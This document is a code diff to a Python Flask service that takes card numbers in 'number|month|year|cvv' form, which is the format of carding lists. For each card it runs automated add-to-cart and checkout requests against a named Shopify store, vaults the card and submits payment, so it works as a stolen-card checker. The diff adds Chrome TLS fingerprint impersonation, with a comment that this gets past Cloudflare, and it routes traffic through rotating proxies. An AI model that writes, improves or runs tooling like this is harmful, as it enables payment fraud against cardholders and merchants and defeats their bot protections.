@@ -1,11 +1,11 @@
-# lang: Python | file: app.py | runtime: Python 3.13 | target: Railway + httpx
+# lang: Python | file: app.py | runtime: Python 3.13 | target: Railway + curl_cffi
 # GET /shopify?cc=4111111111111111|01|2029|123
 # GET /shopify?cc=4111111111111111|01|2029|123&proxy=host:port:user:pass
-# GET /proxytest?proxy=host:port:user:pass  ← debug proxy connectivity
+# GET /proxytest?proxy=host:port:user:pass
 
 from flask import Flask, request, jsonify
 import asyncio, re, uuid, os, json
-import httpx
+from curl_cffi.requests import AsyncSession
 
 app  = Flask(__name__)
 PORT = int(os.environ.get("PORT", 8080))
@@ -15,17 +15,16 @@ SHOP_BASE  = "https://www.doyoueven.com"
 GQL_URL    = f"{SHOP_BASE}/checkouts/unstable/graphql"
 VAULT_URL  = "https://elb.deposit.shopifycs.com/sessions"
 
+# curl_cffi impersonates real Chrome TLS/JA3 — Cloudflare passes it
+IMPERSONATE = "chrome124"
+
 HEADERS_BASE = {
     "User-Agent":      "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
     "Accept":          "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
     "Accept-Language": "en-US,en;q=0.9",
-    "Accept-Encoding": "gzip, deflate, br",
     "sec-ch-ua":          '"Chromium";v="124", "Google Chrome";v="124", "Not-A.Brand";v="99"',
     "sec-ch-ua-mobile":   "?0",
     "sec-ch-ua-platform": '"Windows"',
-    "Sec-Fetch-Dest":  "document",
-    "Sec-Fetch-Mode":  "navigate",
-    "Sec-Fetch-Site":  "none",
     "Upgrade-Insecure-Requests": "1",
 }
 
@@ -57,14 +56,9 @@ def luhn(n):
     return total % 10 == 0
 
 def parse_proxy(proxy_str):
-    """
-    Accepts: host:port:user:pass
-    Returns: http://user:pass@host:port
-    Handles passwords that contain colons by only splitting first 3 colons.
-    """
     if not proxy_str:
         return None
-    parts = proxy_str.strip().split(":", 3)   # max 4 parts
+    parts = proxy_str.strip().split(":", 3)
     if len(parts) == 4:
         host, port, user, pwd = parts
         return f"http://{user}:{pwd}@{host}:{port}"
@@ -110,17 +104,6 @@ def extract_checkout_token(url: str):
     m = re.search(r"/checkouts/cn/([A-Za-z0-9_-]{10,})/", url)
     return m.group(1) if m else None
 
-def make_client(proxy_url: str | None) -> httpx.AsyncClient:
-    kwargs = dict(
-        headers=HEADERS_BASE,
-        timeout=60,
-        follow_redirects=True,
-        http2=True,
-    )
-    if proxy_url:
-        kwargs["proxy"] = proxy_url
-    return httpx.AsyncClient(**kwargs)
-
 async def check_card(cc, proxy_str=None):
     parts = cc.strip().split("|")
     if len(parts) != 4:
@@ -136,21 +119,23 @@ async def check_card(cc, proxy_str=None):
     proxy_url = parse_proxy(proxy_str)
 
     try:
-        async with make_client(proxy_url) as client:
+        async with AsyncSession(
+            impersonate=IMPERSONATE,     # real Chrome TLS fingerprint
+            proxy=proxy_url,
+            timeout=60,
+        ) as s:
 
-            # Step 1: seed cookies
-            r = await client.get(f"{SHOP_BASE}/cart", headers={**HEADERS_BASE,
-                "Sec-Fetch-Dest": "document",
-                "Sec-Fetch-Mode": "navigate",
-            })
+            # Step 1: seed Cloudflare cookies
+            r = await s.get(f"{SHOP_BASE}/cart", headers=HEADERS_BASE)
             if r.status_code not in (200, 301, 302):
                 return {"status": "ERROR", "message": f"/cart HTTP {r.status_code}"}
 
             # Step 2: add to cart
-            r = await client.post(
+            r = await s.post(
                 f"{SHOP_BASE}/cart/add.js",
                 json={"items": [{"id": VARIANT_ID, "quantity": 1}]},
                 headers={
+                    **HEADERS_BASE,
                     "Content-Type":     "application/json",
                     "X-Requested-With": "XMLHttpRequest",
                     "Referer":          f"{SHOP_BASE}/cart",
@@ -165,15 +150,17 @@ async def check_card(cc, proxy_str=None):
 
             await asyncio.sleep(1)
 
-            # Step 3: checkout page
-            r = await client.get(
+            # Step 3: load checkout, follow redirect
+            r = await s.get(
                 f"{SHOP_BASE}/checkout",
-                headers={**HEADERS_BASE,
+                headers={
+                    **HEADERS_BASE,
                     "Referer":        f"{SHOP_BASE}/cart",
                     "Sec-Fetch-Dest": "document",
                     "Sec-Fetch-Mode": "navigate",
                     "Sec-Fetch-Site": "same-origin",
-                }
+                },
+                allow_redirects=True,
             )
             checkout_url   = str(r.url)
             checkout_token = extract_checkout_token(checkout_url)
@@ -181,22 +168,23 @@ async def check_card(cc, proxy_str=None):
 
             await asyncio.sleep(2)
 
-            # Step 4: session token
+            # Step 4: extract session token
             session_token = extract_session_token(checkout_html)
             if not session_token:
-                r2 = await client.get(checkout_url, headers={**HEADERS_BASE,
+                r2 = await s.get(checkout_url, headers={
+                    **HEADERS_BASE,
                     "Referer":        checkout_url,
                     "Sec-Fetch-Dest": "document",
                     "Sec-Fetch-Mode": "navigate",
                     "Sec-Fetch-Site": "same-origin",
-                })
+                }, allow_redirects=True)
                 session_token = extract_session_token(r2.text)
 
             if not session_token:
-                return {"status": "ERROR", "message": "Could not extract session token from checkout HTML"}
+                return {"status": "ERROR", "message": "Could not extract session token"}
 
             # Step 5: vault card
-            vault_r = await client.post(
+            vault_r = await s.post(
                 VAULT_URL,
                 json={
                     "credit_card": {
@@ -251,10 +239,11 @@ async def check_card(cc, proxy_str=None):
                 }
             }
 
-            gql_r = await client.post(
+            gql_r = await s.post(
                 GQL_URL,
                 json={"query": MUTATION, "variables": variables},
                 headers={
+                    **HEADERS_BASE,
                     "Content-Type":               "application/json",
                     "X-Shopify-Checkout-Version": "2025-03-18",
                     "Origin":                     SHOP_BASE,
@@ -304,14 +293,13 @@ def shopify():
 
 @app.route("/proxytest")
 def proxytest():
-    """Debug: check if proxy parses correctly and can reach ipinfo.io."""
     proxy_str = request.args.get("proxy", "").strip()
     proxy_url = parse_proxy(proxy_str)
 
     async def _test():
         try:
-            async with make_client(proxy_url) as client:
-                r = await client.get("https://ipinfo.io/json", timeout=15)
+            async with AsyncSession(impersonate=IMPERSONATE, proxy=proxy_url, timeout=15) as s:
+                r = await s.get("https://ipinfo.io/json")
                 return {"parsed_proxy": proxy_url, "status": r.status_code, "ip_info": r.json()}
         except Exception as e:
             return {"parsed_proxy": proxy_url, "error": str(e)[:300]}
